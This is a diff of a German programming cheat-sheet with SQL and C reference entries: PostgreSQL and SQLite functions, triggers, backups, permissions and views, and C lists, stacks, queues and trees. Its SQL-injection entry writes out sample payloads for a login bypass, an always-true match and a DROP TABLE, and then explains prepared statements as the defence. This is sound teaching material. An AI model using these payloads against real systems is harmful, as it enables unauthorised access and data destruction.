+    nach   INTEGER REFERENCES konto(id),
+    betrag NUMERIC(10,2) NOT NULL,
+    zeit   TIMESTAMP NOT NULL DEFAULT now()
+);
+INSERT INTO konto VALUES (1, 'Lena', 100), (2, 'Omar', 20);
+
+-- LANGUAGE sql: nur SQL, Ergebnis ist das der letzten Anweisung; $$ … $$ umschließt den Rumpf
+CREATE FUNCTION saldo_von(k INTEGER) RETURNS NUMERIC AS $$
+    SELECT saldo FROM konto WHERE id = k;
+$$ LANGUAGE sql;
+
+-- LANGUAGE plpgsql: Variablen (DECLARE), IF, Fehler mit RAISE EXCEPTION
+CREATE OR REPLACE FUNCTION ueberweisen(von_id INTEGER, nach_id INTEGER, summe NUMERIC)
+RETURNS VOID AS $$
+DECLARE
+    stand NUMERIC;
+BEGIN
+    IF summe <= 0 THEN
+        RAISE EXCEPTION 'Betrag muss positiv sein: %', summe;
+    END IF;
+    SELECT saldo INTO stand FROM konto WHERE id = von_id FOR UPDATE;  -- Zeile sperren
+    IF NOT FOUND THEN
+        RAISE EXCEPTION 'Konto % gibt es nicht', von_id;
+    END IF;
+    IF stand < summe THEN
+        RAISE EXCEPTION 'Deckung fehlt: % < %', stand, summe;
+    END IF;
+    UPDATE konto SET saldo = saldo - summe WHERE id = von_id;
+    UPDATE konto SET saldo = saldo + summe WHERE id = nach_id;
+    IF NOT FOUND THEN
+        RAISE EXCEPTION 'Konto % gibt es nicht', nach_id;
+    END IF;
+    INSERT INTO buchung (von, nach, betrag) VALUES (von_id, nach_id, summe);
+END;
+$$ LANGUAGE plpgsql;
+
+SELECT saldo_von(1);
+SELECT ueberweisen(1, 2, 30);
+SELECT * FROM konto ORDER BY id;          -- 70.00 und 50.00, dazu eine Zeile in buchung
+-- SELECT ueberweisen(1, 2, 500);  -> ERROR: Deckung fehlt: 70.00 < 500
+--   Ein Fehler macht den ganzen Aufruf rückgängig: kein halbes Abbuchen.
+-- Parameternamen nicht wie Spalten nennen (sonst "column reference is ambiguous").
+-- Mehrere Zeilen zurück: RETURNS TABLE(name TEXT, saldo NUMERIC) bzw. RETURNS SETOF konto
+--   mit RETURN QUERY SELECT …;  Aufruf: SELECT * FROM f();
+-- Entfernen: DROP FUNCTION ueberweisen(INTEGER, INTEGER, NUMERIC);   psql: \df
+-- Vorlage: Kürzel fnpg
+'''
+
+[[entry]]
+name = "CREATE PROCEDURE (PostgreSQL)"
+topic = "SQL"
+summary = "Prozedur ohne Rückgabewert, Aufruf mit CALL (LANGUAGE sql oder plpgsql)"
+keywords = "procedure prozedur create procedure call plpgsql language sql commit rollback überweisung konto postgresql"
+runs = ["postgres"]
+text = '''
+-- Prozedur statt Funktion: kein Rückgabewert, Aufruf mit CALL statt SELECT,
+-- darf selbst COMMIT/ROLLBACK ausführen (wenn CALL nicht in einem BEGIN-Block steht).
+CREATE TABLE konto (id INTEGER PRIMARY KEY, saldo NUMERIC(10,2) NOT NULL);
+CREATE TABLE buchung (von INTEGER, nach INTEGER, betrag NUMERIC(10,2));
+INSERT INTO konto VALUES (1, 100), (2, 20);
+
+CREATE PROCEDURE einzahlen(k INTEGER, summe NUMERIC)
+LANGUAGE sql
+AS $$
+    UPDATE konto SET saldo = saldo + summe WHERE id = k;
+    INSERT INTO buchung VALUES (NULL, k, summe);
+$$;
+
+CREATE PROCEDURE ueberweisung(von_id INTEGER, nach_id INTEGER, summe NUMERIC)
+LANGUAGE plpgsql
+AS $$
+BEGIN
+    UPDATE konto SET saldo = saldo - summe WHERE id = von_id;
+    UPDATE konto SET saldo = saldo + summe WHERE id = nach_id;
+    IF (SELECT saldo FROM konto WHERE id = von_id) < 0 THEN
+        RAISE EXCEPTION 'Deckung fehlt';   -- beide UPDATEs werden zurückgenommen
+    END IF;
+    INSERT INTO buchung VALUES (von_id, nach_id, summe);
+END;
+$$;
+
+CALL einzahlen(2, 5);
+CALL ueberweisung(1, 2, 30);
+SELECT * FROM konto ORDER BY id;          -- 70.00 und 55.00
+-- CALL ueberweisung(1, 2, 500);  -> ERROR: Deckung fehlt, nichts geändert
+-- Entfernen: DROP PROCEDURE ueberweisung(INTEGER, INTEGER, NUMERIC);
+-- Vorlage: Kürzel proc
+'''
+
+[[entry]]
+name = "CREATE TRIGGER (PostgreSQL)"
+topic = "SQL"
+summary = "Trigger: Funktion RETURNS trigger plus CREATE TRIGGER … FOR EACH ROW, Protokolltabelle"
+keywords = "trigger auslöser create trigger returns trigger for each row execute function before after insert update delete new old tg_op protokoll log postgresql"
+runs = ["postgres"]
+text = '''
+-- Zwei Schritte: 1. Trigger-Funktion (ohne Parameter, RETURNS trigger),
+--                2. CREATE TRIGGER verbindet sie mit Tabelle und Ereignis.
+CREATE TABLE konto (id INTEGER PRIMARY KEY, saldo NUMERIC(10,2) NOT NULL);
+CREATE TABLE konto_log (
+    id       SERIAL PRIMARY KEY,
+    konto_id INTEGER,
+    alt      NUMERIC(10,2),
+    neu      NUMERIC(10,2),
+    aktion   TEXT,                           -- INSERT, UPDATE oder DELETE
+    zeit     TIMESTAMP NOT NULL DEFAULT now()
+);
+
+CREATE FUNCTION konto_protokoll() RETURNS trigger AS $$
+BEGIN
+    IF TG_OP = 'DELETE' THEN                 -- TG_OP: welches Ereignis
+        INSERT INTO konto_log (konto_id, alt, aktion) VALUES (OLD.id, OLD.saldo, TG_OP);
+        RETURN OLD;
+    END IF;
+    INSERT INTO konto_log (konto_id, alt, neu, aktion)
+    VALUES (NEW.id, CASE WHEN TG_OP = 'UPDATE' THEN OLD.saldo END, NEW.saldo, TG_OP);
+    RETURN NEW;
+END;
+$$ LANGUAGE plpgsql;
+
+CREATE TRIGGER konto_log_trg
+AFTER INSERT OR UPDATE OR DELETE ON konto
+FOR EACH ROW EXECUTE FUNCTION konto_protokoll();
+
+-- BEFORE-Trigger prüft/ändert die Zeile vor dem Speichern:
+CREATE FUNCTION nicht_negativ() RETURNS trigger AS $$
+BEGIN
+    IF NEW.saldo < 0 THEN
+        RAISE EXCEPTION 'Saldo von Konto % würde negativ', NEW.id;
+    END IF;
+    RETURN NEW;          -- BEFORE: NEW wird gespeichert; RETURN NULL verwirft die Zeile
+END;
+$$ LANGUAGE plpgsql;
+CREATE TRIGGER nicht_negativ_trg
+BEFORE UPDATE OF saldo ON konto
+FOR EACH ROW EXECUTE FUNCTION nicht_negativ();
+
+INSERT INTO konto VALUES (1, 100), (2, 20);
+UPDATE konto SET saldo = saldo - 30 WHERE id = 1;
+DELETE FROM konto WHERE id = 2;
+SELECT konto_id, alt, neu, aktion FROM konto_log ORDER BY id;
+-- UPDATE konto SET saldo = -5 WHERE id = 1;  -> ERROR: Saldo von Konto 1 würde negativ
+-- OLD: Zeile vorher (UPDATE, DELETE), NEW: nachher (INSERT, UPDATE).
+-- FOR EACH STATEMENT: einmal je Anweisung statt je Zeile (dort kein OLD/NEW).
+-- Vor PostgreSQL 11: EXECUTE PROCEDURE statt EXECUTE FUNCTION (geht weiterhin).
+-- Entfernen: DROP TRIGGER konto_log_trg ON konto;   SQLite-Form: Eintrag "CREATE TRIGGER (SQLite)"
+'''
+
+[[entry]]
+name = "CREATE TRIGGER (SQLite)"
+topic = "SQL"
+summary = "Trigger in SQLite: BEGIN … END direkt im CREATE TRIGGER, Protokolltabelle, RAISE"
+keywords = "trigger auslöser create trigger sqlite before after insert update delete new old raise abort protokoll log when"
+runs = ["sqlite"]
+text = '''
+-- SQLite: die Anweisungen stehen direkt zwischen BEGIN und END (keine Trigger-Funktion).
+CREATE TABLE konto (id INTEGER PRIMARY KEY, saldo REAL NOT NULL);
+CREATE TABLE konto_log (
+    id       INTEGER PRIMARY KEY,           -- zählt selbst hoch
+    konto_id INTEGER,
+    alt      REAL,
+    neu      REAL,
+    zeit     TEXT DEFAULT CURRENT_TIMESTAMP
+);
+
+CREATE TRIGGER konto_log_upd
+AFTER UPDATE OF saldo ON konto
+FOR EACH ROW
+BEGIN
+    INSERT INTO konto_log (konto_id, alt, neu) VALUES (OLD.id, OLD.saldo, NEW.saldo);
+END;
+
+CREATE TRIGGER konto_nicht_negativ
+BEFORE UPDATE OF saldo ON konto
+FOR EACH ROW WHEN NEW.saldo < 0
+BEGIN
+    SELECT RAISE(ABORT, 'Saldo darf nicht negativ werden');
+END;
+
+INSERT INTO konto VALUES (1, 100), (2, 20);
+UPDATE konto SET saldo = saldo - 30 WHERE id = 1;
+SELECT konto_id, alt, neu FROM konto_log;
+-- UPDATE konto SET saldo = -5 WHERE id = 2;
+--   -> Runtime error near line …: Saldo darf nicht negativ werden (19)
+-- OLD/NEW wie in PostgreSQL; nur FOR EACH ROW; .schema konto zeigt auch die Trigger.
+-- Entfernen: DROP TRIGGER konto_log_upd;
+-- Vorlage: Kürzel trig
+'''
+
+[[entry]]
+name = "SQL-Injection / Prepared Statement"
+topic = "SQL"
+summary = "Eingaben nie in den SQL-Text kleben: Platzhalter $1 bzw. ? (PREPARE/EXECUTE)"
+keywords = "injection sql injection einschleusen prepared statement vorbereitet platzhalter parameter bind prepare execute kommentar escape angriff sicherheit login"
+text = '''
+Gefährlich: die Eingabe wird Teil des SQL-Texts
+  sql = "SELECT * FROM nutzer WHERE name = '" + name + "' AND pw = '" + pw + "'"
+  name = admin' --
+    -> SELECT * FROM nutzer WHERE name = 'admin' --' AND pw = '…'
+       -- macht den Rest zum Kommentar: angemeldet ohne Passwort
+  name = x' OR '1'='1      -> … WHERE name = 'x' OR '1'='1' …   trifft jede Zeile
+  name = x'; DROP TABLE nutzer; --      wenn mehrere Anweisungen erlaubt sind
+
+Sicher: Prepared Statement – SQL-Text mit Platzhaltern, Werte getrennt
+(ein Wert wird nie als SQL gelesen, auch nicht mit ' oder --):
+  PostgreSQL:
+    PREPARE login(TEXT, TEXT) AS
+        SELECT * FROM nutzer WHERE name = $1 AND pw = $2;
+    EXECUTE login('admin'' --', 'egal');      findet niemanden
+    DEALLOCATE login;
+  C, libpq:   const char *werte[1] = { name };
+              PQexecParams(conn, "SELECT * FROM nutzer WHERE name = $1",
+                           1, NULL, werte, NULL, NULL, 0);
+  C, SQLite:  sqlite3_prepare_v2(db, "SELECT * FROM nutzer WHERE name = ?", -1, &st, NULL);
+              sqlite3_bind_text(st, 1, name, -1, SQLITE_TRANSIENT);
+  Python:     cur.execute("SELECT * FROM nutzer WHERE name = %s", (name,))   psycopg
+              cur.execute("SELECT * FROM nutzer WHERE name = ?", (name,))    sqlite3
+
+Notlösung Escaping: ' verdoppeln ('O''Neil'); PostgreSQL: quote_literal(x), format('%L', x).
+Tabellen-/Spaltennamen kann man nicht binden: gegen feste Liste prüfen (format('%I', x)).
+Dazu: Datenbank-Benutzer mit knappen Rechten (GRANT), Passwörter nur als Hash.
+'''
+
+[[entry]]
+name = "pg_dump / Sicherung einspielen"
+topic = "SQL"
+summary = "PostgreSQL sichern (pg_dump) und mit psql -f oder \\i einspielen; Inhalt einer Dump-Datei"
+keywords = "pg_dump dump sicherung backup export import wiederherstellen restore einspielen psql pg_restore pg_dumpall restrict unrestrict copy stdin set"
+text = '''
+pg_dump uni > uni.sql             Datenbank als SQL-Skript (Struktur, Daten, Rechte)
+pg_dump -t kunde uni > k.sql      nur eine Tabelle
+pg_dump -s uni > schema.sql       nur Struktur (-a: nur Daten)
+pg_dump --inserts uni > i.sql     INSERT statt COPY (langsamer, aber überall lesbar)
+pg_dump -Fc uni > uni.dump        eigenes Format: pg_restore -d uni2 uni.dump
+pg_dumpall > alles.sql            alle Datenbanken samt Rollen
+
+Einspielen in eine neue Datenbank:
+  createdb uni2
+  psql -d uni2 -f uni.sql          (auch: psql uni2 < uni.sql)
+  in psql:  \c uni2   dann  \i uni.sql
+  psql -v ON_ERROR_STOP=1 -d uni2 -f uni.sql   beim ersten Fehler aufhören
+
+Was in der Datei steht (Reihenfolge):
+  \restrict <zufall>        neu seit PostgreSQL 17.6 (auch 16.10, 15.14 …): sperrt
+                            Backslash-Befehle aus der Datei bis \unrestrict am Ende;
+                            älteres psql meldet: invalid command \restrict
+  SET statement_timeout = 0;  SET client_encoding = 'UTF8'; …   Sitzung einstellen
+  SELECT pg_catalog.set_config('search_path', '', false);  daher public.kunde
+  CREATE TABLE public.kunde (…);  ALTER TABLE public.kunde OWNER TO anna;
+  CREATE SEQUENCE …;  ALTER TABLE ONLY … SET DEFAULT nextval(…);
+  COPY public.kunde (id, name) FROM stdin;   Daten tabulatorgetrennt, Ende: \.
+  SELECT pg_catalog.setval('public.kunde_id_seq', 3, true);
+  ALTER TABLE ONLY public.kunde ADD CONSTRAINT kunde_pkey PRIMARY KEY (id);
+  CREATE INDEX …;  FOREIGN KEY …;  GRANT …;   (Schlüssel und Indizes erst nach den Daten)
+sqlite3 kann so eine Datei nicht lesen (\restrict, SET, COPY … FROM stdin).
+'''
+
+[[entry]]
+name = "GRANT / REVOKE"
+topic = "SQL"
+summary = "Rechte vergeben und entziehen, Rollen (Benutzer, Gruppen) in PostgreSQL"
+keywords = "grant revoke rechte berechtigung privileg rolle benutzer user gruppe create role public zugriff select insert update delete usage schema sequence with grant option"
+text = '''
+CREATE ROLE anna LOGIN PASSWORD 'geheim';   Benutzer = Rolle mit LOGIN (auch CREATE USER)
+CREATE ROLE team;                           Gruppe = Rolle ohne LOGIN
+GRANT team TO anna;                         anna bekommt alle Rechte von team
+
+GRANT SELECT ON kunde TO anna;
+GRANT SELECT, INSERT, UPDATE ON bestellung TO team;
+GRANT UPDATE (ort) ON kunde TO team;        nur diese Spalte
+GRANT SELECT ON ALL TABLES IN SCHEMA public TO anna;   alle vorhandenen Tabellen
+GRANT USAGE ON SCHEMA lager TO anna;        Schema betreten (für Tabellen darin nötig)
+GRANT USAGE ON SEQUENCE bestellung_nr_seq TO team;    INSERT mit SERIAL-Spalte
+GRANT EXECUTE ON FUNCTION saldo_von(INTEGER) TO anna;
+GRANT SELECT ON kunde TO anna WITH GRANT OPTION;      darf das Recht weitergeben
+
+REVOKE INSERT ON bestellung FROM team;
+REVOKE ALL ON kunde FROM PUBLIC;            PUBLIC = jede Rolle
+REVOKE team FROM anna;
+
+Rechte: SELECT INSERT UPDATE DELETE TRUNCATE REFERENCES TRIGGER, ALL PRIVILEGES.
+Der Besitzer (wer die Tabelle angelegt hat) darf alles. Funktionen darf jeder ausführen,
+bis REVOKE EXECUTE … FROM PUBLIC.
+psql: \dp kunde zeigt die Rechte (anna=r/besitzer: r SELECT, a INSERT, w UPDATE, d DELETE,
+      * dahinter: WITH GRANT OPTION),
+      \du die Rollen.  SQLite kennt keine Benutzer: dort zählen die Dateirechte.
+'''
+
+[[entry]]
+name = "VIEW / MATERIALIZED VIEW"
+topic = "SQL"
+summary = "Sicht rechnet bei jedem Lesen neu, materialisierte speichert das Ergebnis (REFRESH)"
+keywords = "materialized view materialisiert sicht refresh aktualisieren zwischenspeichern view unterschied schnell veraltet postgresql"
+runs = ["postgres"]
+text = '''
+CREATE TABLE umsatz (kunde TEXT, betrag NUMERIC(10,2));
+INSERT INTO umsatz VALUES ('Lena', 10), ('Lena', 5), ('Omar', 7);
+
+-- VIEW: nur die gespeicherte Abfrage, jedes SELECT rechnet neu (immer aktuell)
+CREATE VIEW umsatz_v AS
+    SELECT kunde, SUM(betrag) AS summe FROM umsatz GROUP BY kunde;
+-- MATERIALIZED VIEW: das Ergebnis wird gespeichert (schnell, Index möglich),
+-- bleibt aber auf dem Stand bis REFRESH
+CREATE MATERIALIZED VIEW umsatz_mv AS
+    SELECT kunde, SUM(betrag) AS summe FROM umsatz GROUP BY kunde;
+
+INSERT INTO umsatz VALUES ('Omar', 100);
+SELECT * FROM umsatz_v ORDER BY kunde;     -- Omar 107.00
+SELECT * FROM umsatz_mv ORDER BY kunde;    -- Omar 7.00 (veraltet)
+REFRESH MATERIALIZED VIEW umsatz_mv;
+SELECT * FROM umsatz_mv ORDER BY kunde;    -- Omar 107.00
+
+CREATE UNIQUE INDEX ON umsatz_mv (kunde);
+REFRESH MATERIALIZED VIEW CONCURRENTLY umsatz_mv;   -- Lesen bleibt dabei möglich,
+                                                    -- braucht einen UNIQUE INDEX
+-- In eine VIEW schreiben geht nur bei einfachen Sichten (eine Tabelle, kein GROUP BY),
+-- in eine MATERIALIZED VIEW nie.
+-- DROP MATERIALIZED VIEW umsatz_mv;   psql: \dm
+-- SQLite hat keine: CREATE TABLE umsatz_mv AS SELECT …; (neu befüllen = neu anlegen)
+'''
+
+[[entry]]
+name = "Graph in Tabellen"
+topic = "SQL"
+summary = "Netz (wer kennt wen) als Kantentabelle: Kontakte zählen, kürzester Weg mit WITH RECURSIVE"
+keywords = "graph netz netzwerk kante knoten beziehung kennt freunde kontakte zählen grad kürzester weg pfad breitensuche rekursiv recursive kreis zyklus"
+runs = ["sqlite", "postgres"]
+text = '''
+-- Knoten in einer Tabelle, jede Kante (Verbindung) eine Zeile in einer zweiten.
+-- Ungerichtet (kennen sich gegenseitig): beide Richtungen eintragen.
+CREATE TABLE person (id INTEGER PRIMARY KEY, name TEXT NOT NULL);
+CREATE TABLE kennt (
+    von  INTEGER NOT NULL REFERENCES person(id),
+    nach INTEGER NOT NULL REFERENCES person(id),
+    PRIMARY KEY (von, nach)
+);
+INSERT INTO person VALUES (1, 'Ada'), (2, 'Ben'), (3, 'Cem'), (4, 'Dana'), (5, 'Eli');
+INSERT INTO kennt VALUES (1, 2), (2, 1), (2, 3), (3, 2), (3, 4), (4, 3), (1, 5), (5, 1);
+
+-- Kontakte je Person (Grad); LEFT JOIN: auch wer niemanden kennt (0)
+SELECT p.name, COUNT(k.nach) AS kontakte
+FROM person p LEFT JOIN kennt k ON k.von = p.id
+GROUP BY p.id, p.name
+ORDER BY kontakte DESC, p.name;
+
+-- Gemeinsame Bekannte von Ada (1) und Cem (3)
+SELECT p.name
+FROM kennt a JOIN kennt b ON b.nach = a.nach JOIN person p ON p.id = a.nach
+WHERE a.von = 1 AND b.von = 3;
+
+-- Kürzester Weg von Ada (1) zu Dana (4): Schritt für Schritt alle Wege verlängern
+WITH RECURSIVE weg(knoten, pfad, laenge) AS (
+    SELECT 1, CAST(',1,' AS TEXT), 0
+    UNION ALL
+    SELECT k.nach, w.pfad || k.nach || ',', w.laenge + 1
+    FROM weg w JOIN kennt k ON k.von = w.knoten
+    WHERE w.pfad NOT LIKE '%,' || k.nach || ',%'   -- keinen Knoten zweimal (Kreise)
+      AND w.laenge < 10                            -- Obergrenze für große Netze
+)
+SELECT pfad, laenge FROM weg WHERE knoten = 4 ORDER BY laenge LIMIT 1;   -- ,1,2,3,4, | 3
 '''
 
 # ===== C =====
@@ -3451,7 +4139,7 @@ summary = "Compiler-Flags einer Bibliothek holen; GTK-Programm übersetzen"
 keywords = "pkg-config gtk kompilieren bibliothek flags cflags libs linken grafik fenster"
 text = '''
 pkg-config --cflags --libs gtk4     -I-Pfade und -l-Bibliotheken ausgeben
-gcc -Wall -O $(pkg-config --cflags gtk4) hello-gtk.c $(pkg-config --libs gtk4) -o hello-gtk
+gcc -Wall -O $(pkg-config --cflags gtk4) fenster.c $(pkg-config --libs gtk4) -o fenster
   die --libs NACH der Quelldatei (der Linker liest von links nach rechts)
 Makefile:
   CFLAGS += $(shell pkg-config --cflags gtk4)
@@ -3461,11 +4149,306 @@ pkg-config --list-all | grep -i gtk    welche es gibt (gtk4, gtk+-3.0)
 #include <gtk/gtk.h>;  Mathe: gcc x.c -lm  (-lm ans Ende)
 '''
 
-# ===== HP (hardwarenahe Programmierung) =====
+[[entry]]
+name = "Objekte in C (Methoden, Konstruktor)"
+topic = "C"
+summary = "struct mit Funktionszeigern als Methoden, Konstruktor new_…() mit malloc, free"
+keywords = "objekte objekt objektorientiert oop klasse methode funktionszeiger struct konstruktor destruktor new malloc self this"
+text = '''
+typedef struct punkt punkt;               /* Vorab-Deklaration: punkt * im struct nutzbar */
+struct punkt {
+    int x, y;                              /* Daten */
+    void (*print) (punkt *self);           /* "Methode" = Funktionszeiger */
+};
+void punkt_print (punkt *self) { printf ("(%d, %d)\n", self->x, self->y); }
+
+punkt *new_punkt (int x, int y)            /* "Konstruktor" */
+{
+    punkt *p = malloc (sizeof (punkt));
+    if (p == NULL) return NULL;
+    p->x = x;  p->y = y;
+    p->print = punkt_print;                /* Methode eintragen */
+    return p;
+}
+
+punkt *p = new_punkt (1, 2);
+p->print (p);       /* Aufruf: das Objekt selbst mitgeben (in C++ macht das this) */
+free (p);           /* "Destruktor"; hat das Objekt eigene malloc-Felder: die zuerst */
+Vererbung, virtuelle Methoden, Objekt-Arrays: siehe Vererbung in C
+'''
+
+[[entry]]
+name = "Vererbung in C (erstes Element, Cast, union)"
+topic = "C"
+summary = "Basis-struct als erstes Element, Cast auf die Basis, virtuelle print, NULL-terminiertes Objekt-Array"
+keywords = "vererbung erben basisklasse abgeleitet cast virtuell virtuelle methode funktion virtual polymorphie objekte array null terminiert union typ"
+text = '''
+enum { T_ZAHL, T_TEXT };
+typedef struct obj obj;
+struct obj { int typ; void (*print) (obj *self); };           /* Basis */
+typedef struct { obj basis; int wert; } obj_zahl;              /* "erbt": Basis als ERSTES Feld */
+typedef struct { obj basis; const char *text; } obj_text;
+
+void zahl_print (obj *o) { printf ("Zahl %d\n", ((obj_zahl *) o)->wert); }
+void text_print (obj *o) { printf ("Text %s\n", ((obj_text *) o)->text); }
+
+obj *new_zahl (int w)
+{
+    obj_zahl *z = malloc (sizeof (obj_zahl));
+    z->basis.typ = T_ZAHL;  z->basis.print = zahl_print;  z->wert = w;
+    return (obj *) z;        /* erlaubt: Zeiger auf struct = Zeiger auf sein erstes Feld */
+}
+
+obj *liste[] = { new_zahl (42), new_text ("hallo"), NULL };   /* NULL am Ende */
+for (int i = 0; liste[i] != NULL; i++)
+    liste[i]->print (liste[i]);     /* "virtuell": jedes Objekt ruft SEINE Funktion */
+for (int i = 0; liste[i] != NULL; i++)
+    free (liste[i]);
+
+Variante mit union (alle Varianten beginnen mit typ, das darf man über jede lesen):
+  typedef union {
+      int typ;
+      struct { int typ; int wert; } zahl;
+      struct { int typ; const char *text; } text;
+  } objekt;
+  switch (o->typ) { case T_ZAHL: printf ("%d\n", o->zahl.wert); break;  … }
+  sizeof (objekt) = größte Variante; neuer Typ = jeder switch muss geändert werden
+  (Funktionszeiger: nur ein neuer Konstruktor)
+'''
+
+[[entry]]
+name = "Stack (push / pop)"
+topic = "C"
+summary = "Stapel (LIFO) im Array: push legt oben ab, pop nimmt oben weg, mit Grenzen-Prüfung"
+keywords = "stack stapel kellerspeicher lifo push pop oben ablegen array überlauf leer voll"
+text = '''
+#define GROESSE 100
+int stapel[GROESSE];
+int anzahl = 0;                 /* zugleich Index des nächsten freien Platzes */
+
+int push (int x)                /* 1 = ok, 0 = voll */
+{
+    if (anzahl >= GROESSE) return 0;
+    stapel[anzahl++] = x;
+    return 1;
+}
+int pop (int *x)                /* 1 = ok, 0 = leer */
+{
+    if (anzahl <= 0) return 0;
+    *x = stapel[--anzahl];      /* erst verringern, dann lesen */
+    return 1;
+}
+push 1, 2, 3 -> pop liefert 3, 2, 1 (Last In, First Out)
+Aufwand: push O(1), pop O(1)
+Ohne Prüfung: push auf vollen Stack schreibt hinter das Array (Speicherfehler).
+'''
+
+[[entry]]
+name = "FIFO / Ringpuffer (Queue)"
+topic = "C"
+summary = "Warteschlange (FIFO) im Array: Lese- und Schreibindex laufen mit % N im Kreis"
+keywords = "fifo queue warteschlange ringpuffer ring puffer kreis zyklisch first in first out modulo einreihen"
+text = '''
+#define N 8
+int puffer[N];
+int lesen = 0, schreiben = 0, belegt = 0;
+
+int rein (int x)                    /* 1 = ok, 0 = voll */
+{
+    if (belegt == N) return 0;
+    puffer[schreiben] = x;
+    schreiben = (schreiben + 1) % N;  /* am Ende wieder bei 0 */
+    belegt++;
+    return 1;
+}
+int raus (int *x)                   /* 1 = ok, 0 = leer */
+{
+    if (belegt == 0) return 0;
+    *x = puffer[lesen];
+    lesen = (lesen + 1) % N;
+    belegt--;
+    return 1;
+}
+rein 1, 2, 3 -> raus liefert 1, 2, 3 (First In, First Out)
+Ohne Zähler belegt: leer heißt lesen == schreiben, voll heißt (schreiben + 1) % N == lesen
+  (ein Platz bleibt dann immer frei)
+Aufwand: rein O(1), raus O(1) – nichts wird verschoben
+'''
+
+[[entry]]
+name = "Verkettete Liste (einfügen, löschen, node **)"
+topic = "C"
+summary = "Einfach verkettete Liste: vorne/sortiert einfügen, löschen, ausgeben, freigeben – mit Zeiger auf Zeiger"
+keywords = "verkettete liste linked list knoten node next einfügen löschen entfernen sortiert zeiger auf zeiger doppelzeiger freigeben"
+text = '''
+typedef struct knoten {
+    int wert;
+    struct knoten *next;
+} knoten;
+knoten *kopf = NULL;                         /* leere Liste */
+
+Vorne einfügen, O(1):
+  knoten *k = malloc (sizeof (knoten));
+  k->wert = 5;  k->next = kopf;  kopf = k;
+
+Sortiert einfügen, O(n) – pp zeigt auf den Zeiger, der geändert werden muss
+(auch auf kopf selbst: kein Sonderfall für den Anfang):
+  void einfuegen (knoten **pp, int w)
+  {
+      while (*pp != NULL && (*pp)->wert < w)
+          pp = &(*pp)->next;
+      knoten *k = malloc (sizeof (knoten));
+      k->wert = w;
+      k->next = *pp;
+      *pp = k;
+  }
+  Aufruf: einfuegen (&kopf, 7);
+
+Löschen, O(n) (Suchen):
+  void loeschen (knoten **pp, int w)
+  {
+      while (*pp != NULL && (*pp)->wert != w)
+          pp = &(*pp)->next;
+      if (*pp != NULL) { knoten *weg = *pp;  *pp = weg->next;  free (weg); }
+  }
+
+Ausgeben:   for (knoten *p = kopf; p != NULL; p = p->next) printf ("%d ", p->wert);
+Freigeben:  while (kopf != NULL) { knoten *rest = kopf->next;  free (kopf);  kopf = rest; }
+            (NICHT free (p); p = p->next; – p->next ist nach free ungültig)
+Umdrehen, doppelt verkettet: siehe Liste umdrehen
+'''
+
+[[entry]]
+name = "Liste umdrehen / doppelt verkettet"
+topic = "C"
+summary = "Einfach verkettete Liste umdrehen, rückwärts ausgeben; doppelt verkettete Liste einfügen/löschen"
+keywords = "liste umdrehen umkehren reverse rückwärts ausgeben doppelt verkettet prev vorgänger zwei richtungen"
+text = '''
+Umdrehen, O(n), ohne neuen Speicher:
+  knoten *umdrehen (knoten *kopf)
+  {
+      knoten *vorher = NULL;
+      while (kopf != NULL) {
+          knoten *rest = kopf->next;
+          kopf->next = vorher;       /* Zeiger umbiegen */
+          vorher = kopf;
+          kopf = rest;
+      }
+      return vorher;                  /* neuer Kopf */
+  }
+  kopf = umdrehen (kopf);
+
+Rückwärts ausgeben ohne Umdrehen (Rekursion, Stack O(n)):
+  void rueckwaerts (knoten *p) { if (p != NULL) { rueckwaerts (p->next); printf ("%d ", p->wert); } }
+
+Doppelt verkettet:  typedef struct dknoten { int wert; struct dknoten *prev, *next; } dknoten;
+  k nach p einfügen, O(1):
+    k->prev = p;  k->next = p->next;
+    if (p->next != NULL) p->next->prev = k;
+    p->next = k;
+  p löschen, O(1) (einfach verkettet: Vorgänger erst suchen, O(n)):
+    if (p->prev != NULL) p->prev->next = p->next; else kopf = p->next;
+    if (p->next != NULL) p->next->prev = p->prev;
+    free (p);
+'''
+
+[[entry]]
+name = "Binärbaum (einfügen, ausgeben, freigeben)"
+topic = "C"
+summary = "Sortierter Binärbaum: rekursiv einfügen, in Reihenfolge ausgeben, freigeben; Aufwand"
+keywords = "baum binärbaum suchbaum tree binary einfügen ausgeben inorder rekursiv links rechts wurzel blatt ternär freigeben"
+text = '''
+typedef struct baum {
+    int wert;
+    struct baum *links, *rechts;
+} baum;
+baum *wurzel = NULL;
+
+void einfuegen (baum **b, int w)       /* Aufruf: einfuegen (&wurzel, 5); */
+{
+    if (*b == NULL) {
+        *b = malloc (sizeof (baum));
+        (*b)->wert = w;
+        (*b)->links = (*b)->rechts = NULL;
+    }
+    else if (w < (*b)->wert) einfuegen (&(*b)->links, w);
+    else                     einfuegen (&(*b)->rechts, w);
+}
+void ausgeben (baum *b)                 /* links – Knoten – rechts: sortiert */
+{
+    if (b != NULL) { ausgeben (b->links);  printf ("%d ", b->wert);  ausgeben (b->rechts); }
+}
+void freigeben (baum *b)                /* erst die Kinder, dann den Knoten */
+{
+    if (b != NULL) { freigeben (b->links);  freigeben (b->rechts);  free (b); }
+}
+Als Baum zeigen (um 90° gedreht): rechts, Einrückung 4 * tiefe + Wert, links.
+
+5 3 8 1 4 9 eingefügt:       5        Ausgabe: 1 3 4 5 8 9
+                           3   8
+                          1 4    9
+Aufwand: Suchen/Einfügen O(log n), wenn ausgeglichen; sortiert eingefügt entartet er
+  zur Liste: O(n).  Ausgeben, Freigeben O(n).  Rekursionstiefe = Höhe des Baums.
+Ternärbaum: drei Kinder (kleiner / gleich / größer), z. B. für Wörter mit gleichem Anfang.
+'''
+
+[[entry]]
+name = "Datenstrukturen: Aufwand je Operation"
+topic = "C"
+summary = "Landau-Aufwand von Array, sortiertem Array, Liste, Baum, Stack und FIFO je Operation"
+keywords = "aufwand datenstruktur datenstrukturen landau o notation komplexität operation einfügen suchen löschen vergleich array liste baum"
+text = '''
+                    Array        sortiertes Array   verkettete Liste     Binärbaum (ausgeglichen)
+i-tes Element       O(1)         O(1)               O(n)                 –
+Suchen              O(n)         O(log n) binär     O(n)                 O(log n)
+Einfügen            O(1) am Ende O(n) Verschieben   O(1) vorne,          O(log n)
+                                                    O(n) sortiert
+Löschen             O(n)         O(n)               O(n) Suchen,         O(log n)
+                                                    O(1) doppelt verk.
+Alle ausgeben       O(n)         O(n)               O(n)                 O(n)
+Stack push/pop O(1)   FIFO rein/raus O(1)   Liste umdrehen O(n)   alles freigeben O(n)
+Baum entartet (sortiert eingefügt): wie eine Liste, O(n)
+Begründen: "O(n), weil im schlechtesten Fall jeder Knoten einmal angesehen wird"
+'''
+
+[[entry]]
